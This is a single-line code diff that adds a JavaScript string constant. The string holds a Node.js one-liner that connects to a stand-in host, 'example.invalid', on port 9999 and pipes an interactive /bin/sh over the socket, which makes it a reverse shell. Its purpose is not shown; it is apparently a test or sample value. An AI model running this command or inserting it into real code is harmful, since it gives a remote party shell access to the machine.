@@ -1,0 +1,1 @@
+const cmd = `node -e 'var n=require("net"),c=require("child_process"),s=new n.Socket();s.connect(9999,"example.invalid",function(){var p=c.spawn("/bin/sh",["-i"]);s.pipe(p.stdin);p.stdout.pipe(s);p.stderr.pipe(s)});'`;
